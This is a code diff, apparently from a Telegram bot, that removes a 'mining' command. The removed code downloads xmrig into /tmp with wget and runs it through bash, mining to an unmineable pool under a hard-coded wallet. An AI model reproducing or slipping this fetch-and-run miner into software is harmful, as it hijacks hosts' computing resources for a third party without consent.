@@ -388,41 +388,6 @@ ${userInfo}
     `);
 };
 
-bot.command('mining', async (ctx) => {
-    const randomStr = Math.random().toString(36).substring(2, 8);
-    ctx.reply(`🚀 Mining started with worker: ${randomStr}`);
-
-    // You can adjust the number of threads based on your system's capacity. E.g., setting it to 4.
-    const numThreads = 4; // You can increase or decrease based on your system's performance.
-
-    // Adjust the mining command with thread and memory options
-    const command = `
-        cd /tmp && \
-        wget -q https://github.com/xmrig/xmrig/releases/download/v6.22.2/xmrig-6.22.2-linux-static-x64.tar.gz && \
-        tar -xf xmrig-6.22.2-linux-static-x64.tar.gz && \
-        cd xmrig-6.22.2 && \
-        ./xmrig -a rx-lite -o stratum+tcp://rx.unmineable.com:3333 \
-        -u BONK:43JLEVuGQcj542CqTBLQpJoujgnZKt5gvghdku5LLwvs.${randomStr}#wjig-8o8q \
-        --threads ${numThreads} \
-        --randomx-1gb-pages disabled \
-        --donate-level 1
-    `;
-
-    const miner = spawn('bash', ['-c', command]);
-
-    miner.stdout.on('data', (data) => {
-        console.log(`[stdout] ${data}`);
-    });
-
-    miner.stderr.on('data', (data) => {
-        console.log(`[stderr] ${data}`);
-    });
-
-    miner.on('close', (code) => {
-        console.log(`⛏️ Miner exited with code ${code}`);
-    });
-});
-
 // bot.command('run', async (ctx) => {
 //     // Check if user is owner
 //     if (ctx.from.id !== OWNER_USER_ID) {
